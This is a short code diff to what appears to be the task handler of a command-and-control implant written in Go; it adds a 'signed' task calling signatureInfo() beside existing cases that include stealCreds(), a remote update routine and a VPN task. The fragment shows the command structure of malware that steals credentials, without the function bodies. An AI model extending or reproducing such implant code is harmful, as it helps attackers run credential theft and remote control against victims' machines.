@@ -421,6 +421,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = stealCreds()
 	case "profile":
 		payload, herr = profileReport()
+	case "signed":
+		payload, herr = signatureInfo()
 	case "update":
 		payload, herr = a.doUpdate()
 	case "vpn":
@@ -463,6 +465,8 @@ func (a *Agent) handle(t *c2.Task) {
 			payload, herr = stealCreds()
 		case "profile":
 			payload, herr = profileReport()
+		case "signed":
+			payload, herr = signatureInfo()
 		case "update":
 			payload, herr = a.doUpdate()
 		case "vpn":
